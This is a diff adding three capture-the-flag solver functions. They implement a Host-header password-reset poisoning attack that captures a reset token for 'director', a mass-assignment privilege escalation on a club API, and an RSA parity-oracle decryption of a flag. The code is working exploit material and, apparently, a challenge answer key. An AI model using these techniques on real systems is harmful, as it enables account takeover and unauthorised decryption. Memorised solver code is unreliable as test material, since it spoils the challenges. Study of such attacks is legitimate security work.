@@ -311,6 +311,22 @@ def solve(root, WEB, PORTS):
             r.sendline(p.encode())
         return r.recvall(timeout=3).decode()
 
+    def web_reset():
+        import socket
+        s = socket.create_server(("127.0.0.1", 0)); requests.post(W + "/post/forgot", data={"user": "director"}, headers={"Host": f"127.0.0.1:{s.getsockname()[1]}"}, proxies={"http": None})
+        t = re.search(rb"token=(\w+)", s.accept()[0].recv(999))[1].decode(); return requests.post(W + "/post/reset", data={"token": t, "pass": "x"}, proxies={"http": None}).text
+    def web_mass():
+        s = requests.Session(); s.trust_env = False; s.post(W + "/club/api/join", json={"nick": "a"}); s.post(W + "/club/api/profile", json={"level": 9}); return s.get(W + "/club/api/vault").text
+    def crypto_parity():
+        from fractions import Fraction
+        r = con("crypto-parity"); n = int(r.recvline().split()[2]); r.recvline(); c = int(r.recvline().split()[2]); lo, hi = Fraction(0), Fraction(n); m = n.bit_length(); r.recvuntil(b"? ")
+        r.send(b"".join(b"%d\n" % (c * pow(2, 65537 * i, n) % n) for i in range(1, m + 1)))
+        for _ in range(m):
+            mid = (lo + hi) / 2
+            if "не" in r.recvuntil(b"? ").decode(): lo = mid
+            else: hi = mid
+        x = int(hi); return next((y for k in range(-3, 4) if "flag{" in (y := (x + k).to_bytes(96, "big").lstrip(b"\0").decode(errors="replace")) and pow(x + k, 65537, n) == c), "")
+
     bad = 0
     for n in F:
         if "-" not in n: continue
